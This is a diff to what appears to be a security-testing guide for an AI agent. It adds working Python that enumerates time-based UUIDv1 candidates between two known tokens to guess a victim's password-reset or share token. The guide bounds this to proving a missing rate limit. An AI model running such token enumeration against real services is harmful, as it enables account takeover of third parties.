@@ -59,6 +59,26 @@ for i in range(len(toks[0])):
 
 Positions that never change, or change like a clock, show the structure.
 
+None of `guidtool`, `php_mt_seed`, `untwister` or `z3` is in the sandbox. The
+UUIDv1 sandwich needs only the standard library:
+
+```python
+import uuid
+a, b = uuid.UUID("<yours before>"), uuid.UUID("<yours after>")   # same clock_seq and node
+assert a.version == b.version == 1 and a.node == b.node
+for t in range(a.time + 1, b.time):          # 100 ns ticks between your two tokens
+    cand = uuid.UUID(fields=(t & 0xffffffff, (t >> 32) & 0xffff, ((t >> 48) & 0x0fff) | 0x1000,
+                             a.clock_seq_hi_variant, a.clock_seq_low, a.node))
+    print(cand)                               # feed to the reset/share URL, stop at the first hit
+```
+
+Count `b.time - a.time` first: a 50 ms gap is 500,000 candidates, which is a
+finding only if the endpoint has no rate limit and you prove it with a bounded
+run. Narrow the gap by requesting your two tokens in the same burst as the
+victim's request. For `mt_rand`/`Math.random` state recovery, describe the
+weakness with the collected samples and the generator named in the source or
+bundle; full seed cracking needs tools the sandbox does not have.
+
 Source review (white-box): grep for `Math.random`, `mt_rand`, `rand(`, `uniqid`,
 `random.random`, `new Random(`, `uuid1`, `time()` near token generation — see
 `custom/source_aware_sast`. Reference: `search_payload_reference(query="uuid v1 sandwich", topic="crypto")`.
